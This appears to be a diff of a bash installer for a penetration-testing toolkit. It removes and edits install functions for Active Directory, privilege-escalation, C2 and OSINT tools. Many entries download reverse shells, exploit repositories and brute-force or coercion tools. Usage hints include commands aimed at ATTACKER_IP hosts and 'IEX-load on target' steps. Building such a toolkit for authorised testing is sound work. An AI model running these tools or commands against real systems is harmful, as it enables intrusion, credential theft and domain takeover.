@@ -740,12 +740,12 @@ declare -A CATEGORY_LABEL=(
   [optimize]="System Optimization (VM/Bare-Metal)"
 )
 declare -A CATEGORY_TOOLS=(
-  [osint]="theharvester amass sherlock maigret ghunt sublist3r metagoofil holehe h8mail shodan_cli bbot subfinder breach_parse"
-  [webapp]="ffuf sqlmap nuclei httpx katana feroxbuster wfuzz testssl arjun jwt_tool xsstrike webanalyze cmsmap sslyze"
+  [osint]="theharvester amass sherlock maigret ghunt metagoofil holehe shodan_cli bbot subfinder"
+  [webapp]="ffuf sqlmap nuclei httpx katana feroxbuster wfuzz testssl arjun jwt_tool xsstrike webanalyze sslyze"
   [phishing]="gophish"
-  [ad]="impacket_stable impacket bloodhound bloodhound_ctl bloodhound_cli bloodhound_py bloodbash bloodyad certipy_ad asrepcatcher ldapdomaindump adidnsdump group3r adrecon adpathfinder netexec sccmsecrets pre2k prenum invoke_pre2kspray bofhound adexplorersnapshot pkinit_tools pywhisker targeted_kerberoast timeroast inveigh domain_password_spray coercer kerbrute enum4linux_ng sharphound rusthound soaphound soapy adwsdomaindump rubeus smbmap windapsearch mitm6 trevorspray pypykatz lsassy donpapi hekatomb powersploit nishang powermad pyldapsearch petitpotam krbrelayx spoolsample dfscoerce shadowcoerce webclientservicescanner plumhound pingcastle sharpldapmonitor sccmhound sift certify forgecert stifle adcspwn add_altsecidmapping whisker nopac sam_the_admin sharpsccm pxethief cmloot dsinternals adcstemplate"
-  [privesc]="peass_ng pspy linux_exploit_suggester seatbelt privesccheck printspoofer rawcopy set_userrights"
-  [c2]="penelope sliver rlwrap php_reverse_shell netcat64 chisel donut evilginx pypsrp hydra crowbar"
+  [ad]="impacket_stable impacket bloodhound bloodhound_ctl bloodhound_cli bloodhound_py bloodbash bloodyad certipy_ad asrepcatcher ldapdomaindump adidnsdump group3r adrecon adpathfinder netexec sccmsecrets pre2k invoke_pre2kspray bofhound adexplorersnapshot pkinit_tools pywhisker targeted_kerberoast timeroast inveigh domain_password_spray coercer enum4linux_ng sharphound rusthound soaphound soapy adwsdomaindump rubeus smbmap trevorspray pypykatz lsassy donpapi hekatomb pyldapsearch petitpotam krbrelayx plumhound pingcastle sharpldapmonitor sccmhound sift certify stifle add_altsecidmapping whisker sharpsccm cmloot dsinternals adcstemplate"
+  [privesc]="peass_ng pspy linux_exploit_suggester seatbelt privesccheck set_userrights"
+  [c2]="penelope sliver rlwrap php_reverse_shell chisel donut evilginx pypsrp hydra"
   [pivot]="ligolo_ng rdp2tcp remmina xfreerdp3"
   [recon]="naabu masscan gobuster dirsearch smb_killer udpz rustscan nessus"
   [web]="updog"
@@ -1138,22 +1138,6 @@ install_coercer() {
   dry_or_run "Installing Coercer via pipx" pipx install coercer
 }
 
-TOOL_NAME[kerbrute]="Kerbrute"
-TOOL_DESC[kerbrute]="Fast Kerberos pre-auth username enumeration and password spraying — no lockout-triggering LDAP/SMB binds."
-TOOL_CHECK[kerbrute]="cmd:kerbrute file:$HOME/go/bin/kerbrute"
-install_kerbrute() {
-  if is_installed_cmd kerbrute || is_installed_file "$HOME/go/bin/kerbrute"; then
-    skip "Kerbrute"
-    return 0
-  fi
-  check_tool go golang-go
-  dry_or_run "Installing kerbrute via go install" go install "$(rf_go_spec github.com/ropnop/kerbrute)"
-  if ! grep -q 'HOME/go/bin' "$HOME/.zshrc" 2>/dev/null; then
-    echo 'export PATH=$PATH:$HOME/go/bin' >> "$HOME/.zshrc"
-    info "Added \$HOME/go/bin to PATH in ~/.zshrc — restart your shell or 'source ~/.zshrc'"
-  fi
-}
-
 TOOL_NAME[enum4linux_ng]="enum4linux-ng"
 TOOL_DESC[enum4linux_ng]="Modernized SMB/AD enumeration (users, groups, shares, policy) — actively maintained successor to enum4linux."
 TOOL_CHECK[enum4linux_ng]="apt:enum4linux-ng"
@@ -1222,17 +1206,6 @@ install_adpathfinder() {
   dry_or_run "Installing AD-PathFinder (editable)" bash -c \
     "cd '$TOOLS_DIR/AD-PathFinder' && '$TOOLS_DIR/AD-PathFinder/.venv/bin/pip' install -q -e ."
   info "Run via: $TOOLS_DIR/AD-PathFinder/.venv/bin/adpathfinder --help (or activate the venv first)"
-}
-
-TOOL_NAME[prenum]="prenum"
-TOOL_DESC[prenum]="Windows-based pre2k alternative — finds AD computer accounts with default pre-Windows-2000 passwords, can reflectively load Rubeus/Certify to act on them."
-TOOL_CHECK[prenum]="file:$TOOLS_DIR/prenum/.git"
-install_prenum() {
-  is_installed_file "$TOOLS_DIR/prenum/.git" && { skip "prenum"; return 0; }
-  check_tool git git
-  ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning prenum" rf_clone --quiet https://github.com/4ndr34z/prenum "$TOOLS_DIR/prenum" || return 1
-  info "Windows tool — build/transfer to a Windows host on the target network."
 }
 
 TOOL_NAME[invoke_pre2kspray]="Invoke-Pre2kSpray"
@@ -1371,16 +1344,6 @@ install_php_reverse_shell() {
   ensure_dir "$TOOLS_DIR/shells"
   dry_or_run "Downloading php_reverse_shell.php" bash -c \
     "rf_wget -q -O '$TOOLS_DIR/shells/php_reverse_shell.php' https://raw.githubusercontent.com/ivan-sincek/php-reverse-shell/refs/heads/master/src/reverse/php_reverse_shell.php" || return 1
-}
-
-TOOL_NAME[netcat64]="Netcat64 (Windows)"
-TOOL_DESC[netcat64]="Static nc64.exe binary for Windows targets — reverse/bind shells on hosts with no netcat installed."
-TOOL_CHECK[netcat64]="file:$TOOLS_DIR/windows-bins/nc64.exe"
-install_netcat64() {
-  is_installed_file "$TOOLS_DIR/windows-bins/nc64.exe" && { skip "Netcat64"; return 0; }
-  ensure_dir "$TOOLS_DIR/windows-bins"
-  dry_or_run "Downloading nc64.exe" bash -c \
-    "rf_wget -q -O '$TOOLS_DIR/windows-bins/nc64.exe' https://github.com/int0x33/nc.exe/raw/refs/heads/master/nc64.exe" || return 1
 }
 
 TOOL_NAME[chisel]="Chisel"
@@ -1945,14 +1908,6 @@ install_ghunt() {
   info "Run 'ghunt login' once to authenticate before using its lookup commands."
 }
 
-TOOL_NAME[sublist3r]="Sublist3r"
-TOOL_DESC[sublist3r]="Subdomain enumeration aggregating multiple search engines and DNS sources."
-TOOL_CHECK[sublist3r]="apt:sublist3r"
-install_sublist3r() {
-  is_installed_apt sublist3r && { skip "Sublist3r"; return 0; }
-  apt_install sublist3r "pipx install sublist3r  (https://github.com/aboul3la/Sublist3r)"
-}
-
 TOOL_NAME[metagoofil]="Metagoofil"
 TOOL_DESC[metagoofil]="Harvests public documents (pdf/doc/xls/etc.) from a domain and extracts metadata (authors, software, paths)."
 TOOL_CHECK[metagoofil]="apt:metagoofil"
@@ -1968,15 +1923,6 @@ install_holehe() {
   is_installed_pipx holehe && { skip "Holehe"; return 0; }
   check_tool pipx pipx
   dry_or_run "Installing Holehe via pipx" pipx install holehe
-}
-
-TOOL_NAME[h8mail]="h8mail"
-TOOL_DESC[h8mail]="Email breach/OSINT hunting across breach-data sources (local + API-backed, incl. HaveIBeenPwned)."
-TOOL_CHECK[h8mail]="pipx:h8mail"
-install_h8mail() {
-  is_installed_pipx h8mail && { skip "h8mail"; return 0; }
-  check_tool pipx pipx
-  dry_or_run "Installing h8mail via pipx" pipx install h8mail
 }
 
 TOOL_NAME[shodan_cli]="Shodan CLI"
@@ -2140,17 +2086,6 @@ install_subfinder() {
   fi
 }
 
-TOOL_NAME[breach_parse]="breach-parse"
-TOOL_DESC[breach_parse]="Greps a local BreachCompilation dataset for a target domain to pull leaked email:password pairs (you supply the dataset)."
-TOOL_CHECK[breach_parse]="file:$TOOLS_DIR/breach-parse/.git"
-install_breach_parse() {
-  is_installed_file "$TOOLS_DIR/breach-parse/.git" && { skip "breach-parse"; return 0; }
-  check_tool git git
-  ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning breach-parse" rf_clone --quiet https://github.com/hmaverickadams/breach-parse "$TOOLS_DIR/breach-parse" || return 1
-  info "Needs the BreachCompilation dataset locally. Run: $TOOLS_DIR/breach-parse/breach-parse.sh @<DOMAIN> out.txt /path/to/BreachCompilation/"
-}
-
 # ── Web App Pentesting (additions) ─────────────────────────────
 TOOL_NAME[webanalyze]="webanalyze"
 TOOL_DESC[webanalyze]="Wappalyzer fingerprinting at scale (Go) — crawl and tech-ID many hosts quickly."
@@ -2163,16 +2098,6 @@ install_webanalyze() {
     echo 'export PATH=$PATH:$HOME/go/bin' >> "$HOME/.zshrc"
     info "Added \$HOME/go/bin to PATH in ~/.zshrc — restart your shell or 'source ~/.zshrc'"
   fi
-}
-
-TOOL_NAME[cmsmap]="CMSmap"
-TOOL_DESC[cmsmap]="Multi-CMS scanner (WordPress/Joomla/Drupal) — enumerates and flags known-vuln versions/plugins."
-TOOL_CHECK[cmsmap]="pipx:cmsmap cmd:cmsmap"
-install_cmsmap() {
-  is_installed_pipx cmsmap && { skip "CMSmap"; return 0; }
-  is_installed_cmd cmsmap && { skip "CMSmap"; return 0; }
-  check_tool pipx pipx
-  dry_or_run "Installing CMSmap via pipx" pipx install "$(rf_git_spec https://github.com/Dionach/CMSmap.git)"
 }
 
 TOOL_NAME[sslyze]="SSLyze"
@@ -2260,40 +2185,7 @@ install_hydra() {
   apt_install hydra "https://github.com/vanhauser-thc/thc-hydra"
 }
 
-TOOL_NAME[crowbar]="Crowbar"
-TOOL_DESC[crowbar]="Brute-force tool aimed at protocols hydra handles poorly — notably RDP and key-based SSH/OpenVPN."
-TOOL_CHECK[crowbar]="file:$TOOLS_DIR/crowbar/.git"
-install_crowbar() {
-  is_installed_file "$TOOLS_DIR/crowbar/.git" && { skip "Crowbar"; return 0; }
-  check_tool git git
-  ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning Crowbar" rf_clone --quiet https://github.com/galkan/crowbar "$TOOLS_DIR/crowbar" || return 1
-  info "Run via: python3 $TOOLS_DIR/crowbar/crowbar.py -b rdp -s <IP>/32 -u <USER> -C <WORDLIST>"
-}
-
 # ── Privilege Escalation (additions) ───────────────────────────
-TOOL_NAME[printspoofer]="PrintSpoofer"
-TOOL_DESC[printspoofer]="Abuses SeImpersonatePrivilege via the print spooler named pipe to escalate a service account to SYSTEM (Windows)."
-TOOL_CHECK[printspoofer]="file:$TOOLS_DIR/windows-bins/PrintSpoofer64.exe"
-install_printspoofer() {
-  is_installed_file "$TOOLS_DIR/windows-bins/PrintSpoofer64.exe" && { skip "PrintSpoofer"; return 0; }
-  ensure_dir "$TOOLS_DIR/windows-bins"
-  dry_or_run "Downloading PrintSpoofer64.exe" bash -c \
-    "rf_wget -q -O '$TOOLS_DIR/windows-bins/PrintSpoofer64.exe' https://github.com/itm4n/PrintSpoofer/releases/latest/download/PrintSpoofer64.exe" || return 1
-  info "Windows tool — transfer to target: PrintSpoofer64.exe -i -c cmd"
-}
-
-TOOL_NAME[rawcopy]="RawCopy"
-TOOL_DESC[rawcopy]="Raw-copies locked files (NTDS.dit, SAM/SYSTEM hives) using SeBackupPrivilege (Windows)."
-TOOL_CHECK[rawcopy]="file:$TOOLS_DIR/RawCopy/.git"
-install_rawcopy() {
-  is_installed_file "$TOOLS_DIR/RawCopy/.git" && { skip "RawCopy"; return 0; }
-  check_tool git git
-  ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning RawCopy" rf_clone --quiet https://github.com/jschicht/RawCopy "$TOOLS_DIR/RawCopy" || return 1
-  info "Windows tool — the prebuilt RawCopy64.exe is in the repo; transfer it to the target."
-}
-
 TOOL_NAME[set_userrights]="Set-UserRights.ps1"
 TOOL_DESC[set_userrights]="PowerShell to enumerate/assign Windows user-rights assignments (e.g. grant SeBackup/SeImpersonate) for privesc."
 TOOL_CHECK[set_userrights]="file:$TOOLS_DIR/windows-scripts/SCOM-Scripts-and-SQL/.git"
@@ -2314,27 +2206,6 @@ install_smbmap() {
   is_installed_cmd smbmap && { skip "smbmap"; return 0; }
   check_tool pipx pipx
   dry_or_run "Installing smbmap via pipx" pipx install smbmap
-}
-
-TOOL_NAME[windapsearch]="windapsearch"
-TOOL_DESC[windapsearch]="Scripted LDAP enumeration (users, groups, privileged accounts, computers) from a Linux box with domain creds."
-TOOL_CHECK[windapsearch]="file:$TOOLS_DIR/windapsearch/.git"
-install_windapsearch() {
-  is_installed_file "$TOOLS_DIR/windapsearch/.git" && { skip "windapsearch"; return 0; }
-  check_tool git git
-  ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning windapsearch" rf_clone --quiet https://github.com/ropnop/windapsearch "$TOOLS_DIR/windapsearch" || return 1
-  info "Run via: python3 $TOOLS_DIR/windapsearch/windapsearch.py -d <DOMAIN> -u <USER> -p <PASS> --da"
-}
-
-TOOL_NAME[mitm6]="mitm6"
-TOOL_DESC[mitm6]="IPv6 DNS takeover (rogue DHCPv6 + WPAD) to coerce auth for relaying — pairs with ntlmrelayx."
-TOOL_CHECK[mitm6]="pipx:mitm6 cmd:mitm6"
-install_mitm6() {
-  is_installed_pipx mitm6 && { skip "mitm6"; return 0; }
-  is_installed_cmd mitm6 && { skip "mitm6"; return 0; }
-  check_tool pipx pipx
-  dry_or_run "Installing mitm6 via pipx" pipx install mitm6
 }
 
 TOOL_NAME[trevorspray]="TREVORspray"
@@ -2387,38 +2258,6 @@ install_hekatomb() {
   dry_or_run "Installing HEKATOMB via pipx" pipx install hekatomb
 }
 
-TOOL_NAME[powersploit]="PowerSploit (PowerView/PowerUp)"
-TOOL_DESC[powersploit]="Classic PowerShell offensive suite — provides PowerView (AD recon/ACL abuse/user hunting), PowerUp (local privesc checks) and Get-GPPPassword."
-TOOL_CHECK[powersploit]="file:$TOOLS_DIR/windows-scripts/PowerSploit/.git"
-install_powersploit() {
-  is_installed_file "$TOOLS_DIR/windows-scripts/PowerSploit/.git" && { skip "PowerSploit"; return 0; }
-  check_tool git git
-  ensure_dir "$TOOLS_DIR/windows-scripts"
-  dry_or_run "Cloning PowerSploit" rf_clone --quiet https://github.com/PowerShellMafia/PowerSploit "$TOOLS_DIR/windows-scripts/PowerSploit" || return 1
-  info "PowerShell scripts — host over HTTP and IEX-load on target (Recon/PowerView.ps1, Privesc/PowerUp.ps1, Exfiltration/Get-GPPPassword.ps1)."
-}
-
-TOOL_NAME[nishang]="Nishang"
-TOOL_DESC[nishang]="PowerShell offensive framework (shells, Invoke-Mimikatz, enumeration, exfil) for Windows post-exploitation."
-TOOL_CHECK[nishang]="file:$TOOLS_DIR/windows-scripts/nishang/.git"
-install_nishang() {
-  is_installed_file "$TOOLS_DIR/windows-scripts/nishang/.git" && { skip "Nishang"; return 0; }
-  check_tool git git
-  ensure_dir "$TOOLS_DIR/windows-scripts"
-  dry_or_run "Cloning Nishang" rf_clone --quiet https://github.com/samratashok/nishang "$TOOLS_DIR/windows-scripts/nishang" || return 1
-  info "PowerShell scripts — transfer/IEX-load on the Windows target."
-}
-
-TOOL_NAME[powermad]="Powermad"
-TOOL_DESC[powermad]="Windows-native machine-account creation/management (New-MachineAccount) — the setup step for RBCD attacks."
-TOOL_CHECK[powermad]="file:$TOOLS_DIR/windows-scripts/Powermad.ps1"
-install_powermad() {
-  is_installed_file "$TOOLS_DIR/windows-scripts/Powermad.ps1" && { skip "Powermad"; return 0; }
-  ensure_dir "$TOOLS_DIR/windows-scripts"
-  dry_or_run "Downloading Powermad.ps1" bash -c \
-    "rf_wget -q -O '$TOOLS_DIR/windows-scripts/Powermad.ps1' https://raw.githubusercontent.com/Kevin-Robertson/Powermad/master/Powermad.ps1" || return 1
-}
-
 TOOL_NAME[pyldapsearch]="pyldapsearch"
 TOOL_DESC[pyldapsearch]="Runs ad-hoc LDAP queries and logs them in a format BOFHound can convert to BloodHound JSON — the Linux companion to bofhound."
 TOOL_CHECK[pyldapsearch]="pipx:pyldapsearch cmd:pyldapsearch"
@@ -2449,49 +2288,6 @@ install_krbrelayx() {
   ensure_dir "$TOOLS_DIR"
   dry_or_run "Cloning krbrelayx" rf_clone --quiet https://github.com/dirkjanm/krbrelayx "$TOOLS_DIR/krbrelayx" || return 1
   info "Needs Impacket. Scripts (krbrelayx.py, printerbug.py, dnstool.py, addspn.py) in $TOOLS_DIR/krbrelayx"
-}
-
-TOOL_NAME[spoolsample]="SpoolSample"
-TOOL_DESC[spoolsample]="MS-RPRN (Print Spooler) authentication coercion from Windows (.NET)."
-TOOL_CHECK[spoolsample]="file:$TOOLS_DIR/SpoolSample/.git"
-install_spoolsample() {
-  is_installed_file "$TOOLS_DIR/SpoolSample/.git" && { skip "SpoolSample"; return 0; }
-  check_tool git git
-  ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning SpoolSample" rf_clone --quiet https://github.com/leechristensen/SpoolSample "$TOOLS_DIR/SpoolSample" || return 1
-  info "Source only — build in Visual Studio, then run on Windows: SpoolSample.exe <TARGET_FQDN> <ATTACKER_HOST>"
-}
-
-TOOL_NAME[dfscoerce]="DFSCoerce"
-TOOL_DESC[dfscoerce]="MS-DFSNM authentication coercion (works when the print spooler is disabled; DFS runs on DCs)."
-TOOL_CHECK[dfscoerce]="file:$TOOLS_DIR/DFSCoerce/.git"
-install_dfscoerce() {
-  is_installed_file "$TOOLS_DIR/DFSCoerce/.git" && { skip "DFSCoerce"; return 0; }
-  check_tool git git
-  ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning DFSCoerce" rf_clone --quiet https://github.com/Wh04m1001/DFSCoerce "$TOOLS_DIR/DFSCoerce" || return 1
-  info "Needs Impacket. Run via: python3 $TOOLS_DIR/DFSCoerce/dfscoerce.py -u <USER> -p <PASS> -d <DOMAIN> <ATTACKER_IP> <TARGET_IP>"
-}
-
-TOOL_NAME[shadowcoerce]="ShadowCoerce"
-TOOL_DESC[shadowcoerce]="MS-FSRVP (shadow-copy) authentication coercion — another spooler-off fallback."
-TOOL_CHECK[shadowcoerce]="file:$TOOLS_DIR/ShadowCoerce/.git"
-install_shadowcoerce() {
-  is_installed_file "$TOOLS_DIR/ShadowCoerce/.git" && { skip "ShadowCoerce"; return 0; }
-  check_tool git git
-  ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning ShadowCoerce" rf_clone --quiet https://github.com/ShutdownRepo/ShadowCoerce "$TOOLS_DIR/ShadowCoerce" || return 1
-  info "Needs Impacket. Run via: python3 $TOOLS_DIR/ShadowCoerce/shadowcoerce.py -u <USER> -p <PASS> -d <DOMAIN> <ATTACKER_IP> <TARGET_IP>"
-}
-
-TOOL_NAME[webclientservicescanner]="WebclientServiceScanner"
-TOOL_DESC[webclientservicescanner]="Checks which hosts have the WebClient (WebDAV) service running — prime targets for HTTP-based relay coercion."
-TOOL_CHECK[webclientservicescanner]="pipx:webclientservicescanner cmd:webclientservicescanner"
-install_webclientservicescanner() {
-  is_installed_pipx webclientservicescanner && { skip "WebclientServiceScanner"; return 0; }
-  is_installed_cmd webclientservicescanner && { skip "WebclientServiceScanner"; return 0; }
-  check_tool pipx pipx
-  dry_or_run "Installing WebclientServiceScanner via pipx" pipx install "$(rf_git_spec https://github.com/Hackndo/WebclientServiceScanner)"
 }
 
 TOOL_NAME[plumhound]="PlumHound"
@@ -2574,17 +2370,6 @@ install_certify() {
   info "GhostPack ships source only — build in Visual Studio, then run on Windows: Certify.exe find /vulnerable"
 }
 
-TOOL_NAME[forgecert]="ForgeCert"
-TOOL_DESC[forgecert]="GhostPack tool to forge client-auth certs from a stolen CA key (ADCS golden-cert attack) — Windows (.NET)."
-TOOL_CHECK[forgecert]="file:$TOOLS_DIR/ForgeCert/.git"
-install_forgecert() {
-  is_installed_file "$TOOLS_DIR/ForgeCert/.git" && { skip "ForgeCert"; return 0; }
-  check_tool git git
-  ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning ForgeCert" rf_clone --quiet https://github.com/GhostPack/ForgeCert "$TOOLS_DIR/ForgeCert" || return 1
-  info "GhostPack ships source only — build in Visual Studio, then run on Windows."
-}
-
 TOOL_NAME[stifle]="Stifle"
 TOOL_DESC[stifle]="Writes explicit certificate mappings to altSecurityIdentities (ESC14 abuse) — Windows (.NET)."
 TOOL_CHECK[stifle]="file:$TOOLS_DIR/Stifle/.git"
@@ -2594,17 +2379,6 @@ install_stifle() {
   ensure_dir "$TOOLS_DIR"
   dry_or_run "Cloning Stifle" rf_clone --quiet https://github.com/logangoins/Stifle "$TOOLS_DIR/Stifle" || return 1
   info "Source only — build with 'dotnet build -c Release', then run on Windows."
-}
-
-TOOL_NAME[adcspwn]="ADCSPwn"
-TOOL_DESC[adcspwn]="Relays a coerced machine-account auth to the ADCS web-enrollment endpoint to obtain a cert (needs a WebClient target)."
-TOOL_CHECK[adcspwn]="file:$TOOLS_DIR/ADCSPwn/.git"
-install_adcspwn() {
-  is_installed_file "$TOOLS_DIR/ADCSPwn/.git" && { skip "ADCSPwn"; return 0; }
-  check_tool git git
-  ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning ADCSPwn" rf_clone --quiet https://github.com/bats3c/ADCSPwn "$TOOLS_DIR/ADCSPwn" || return 1
-  info "Run via: python3 $TOOLS_DIR/ADCSPwn/adcspwn.py --adcs <CA> --port 445 (needs its requirements)."
 }
 
 TOOL_NAME[add_altsecidmapping]="Add-AltSecIDMapping.ps1"
@@ -2629,28 +2403,6 @@ install_whisker() {
   info "Source only — build in Visual Studio, then run on Windows: Whisker.exe add /target:<VICTIM>"
 }
 
-TOOL_NAME[nopac]="noPac"
-TOOL_DESC[nopac]="CVE-2021-42278/42287 (sAMAccountName spoofing) — impersonates a DC to DCSync/escalate to Domain Admin (lab/ROE only)."
-TOOL_CHECK[nopac]="file:$TOOLS_DIR/noPac/.git"
-install_nopac() {
-  is_installed_file "$TOOLS_DIR/noPac/.git" && { skip "noPac"; return 0; }
-  check_tool git git
-  ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning noPac" rf_clone --quiet https://github.com/Ridter/noPac "$TOOLS_DIR/noPac" || return 1
-  info "Needs Impacket. Run via: python3 $TOOLS_DIR/noPac/noPac.py <DOMAIN>/<USER>:<PASS> -dc-ip <DC_IP> --impersonate administrator"
-}
-
-TOOL_NAME[sam_the_admin]="sam-the-admin"
-TOOL_DESC[sam_the_admin]="Alternate automated exploit for the same CVE-2021-42278/42287 (sAMAccountName) chain."
-TOOL_CHECK[sam_the_admin]="file:$TOOLS_DIR/sam-the-admin/.git"
-install_sam_the_admin() {
-  is_installed_file "$TOOLS_DIR/sam-the-admin/.git" && { skip "sam-the-admin"; return 0; }
-  check_tool git git
-  ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning sam-the-admin" rf_clone --quiet https://github.com/WazeHell/sam-the-admin "$TOOLS_DIR/sam-the-admin" || return 1
-  info "Needs Impacket. Run via: python3 $TOOLS_DIR/sam-the-admin/sam_the_admin.py <DOMAIN>/<USER>:<PASS> -dc-ip <DC_IP> -shell"
-}
-
 TOOL_NAME[sharpsccm]="SharpSCCM"
 TOOL_DESC[sharpsccm]="SCCM/MECM recon and abuse (NAA/credential extraction, client-push coercion) — Windows (.NET)."
 TOOL_CHECK[sharpsccm]="file:$TOOLS_DIR/SharpSCCM/.git"
@@ -2660,17 +2412,6 @@ install_sharpsccm() {
   ensure_dir "$TOOLS_DIR"
   dry_or_run "Cloning SharpSCCM" rf_clone --quiet https://github.com/Mayyhem/SharpSCCM "$TOOLS_DIR/SharpSCCM" || return 1
   info "Source only — build in Visual Studio, then run on Windows: SharpSCCM.exe local site-info"
-}
-
-TOOL_NAME[pxethief]="PXEThief"
-TOOL_DESC[pxethief]="Steals and cracks SCCM PXE boot-media secrets (media variables, NAA creds)."
-TOOL_CHECK[pxethief]="file:$TOOLS_DIR/PXEThief/.git"
-install_pxethief() {
-  is_installed_file "$TOOLS_DIR/PXEThief/.git" && { skip "PXEThief"; return 0; }
-  check_tool git git
-  ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning PXEThief" rf_clone --quiet https://github.com/MWR-CyberSec/PXEThief "$TOOLS_DIR/PXEThief" || return 1
-  info "Needs its Python requirements (pip install -r requirements.txt in a venv). Run via: python3 $TOOLS_DIR/PXEThief/pxethief.py 2 <DP_OR_PXE_IP>"
 }
 
 TOOL_NAME[cmloot]="CMLoot"
@@ -3903,7 +3644,7 @@ sys_apt_or_go() {
 
 # Tools that fix-missing installs and the catalog already has
 # installers for — reuse them (skips cleanly when already installed).
-NEWVM_TOOLS="impacket_stable impacket netexec peass_ng chisel proxychains_ng mitm6 amass sqlmap hydra wfuzz ffuf gobuster enum4linux_ng theharvester plumhound remmina xfreerdp3 masscan naabu"
+NEWVM_TOOLS="impacket_stable impacket netexec peass_ng chisel proxychains_ng amass sqlmap hydra wfuzz ffuf gobuster enum4linux_ng theharvester plumhound remmina xfreerdp3 masscan naabu"
 sys_newvm_tools() {
   local k
   for k in $NEWVM_TOOLS; do
@@ -3914,7 +3655,7 @@ sys_newvm_tools() {
 
 # ── Personal toolset — your own pick, installed on every new VM ──
 # Edit this list to add/remove what `newvm` brings along for you.
-MY_TOOLSET="netcat64 ligolo_ng rubeus mimikatz php_reverse_shell pkinit_tools pywhisker \
+MY_TOOLSET="ligolo_ng rubeus mimikatz php_reverse_shell pkinit_tools pywhisker \
 targeted_kerberoast sliver lazagne sysinternals certify updog adidnsdump soapy \
 adwsdomaindump bofhound inveigh domain_password_spray trevorspray smb_killer udpz \
 rusthound penelope rlwrap pre2k bloodhound bloodhound_ctl \
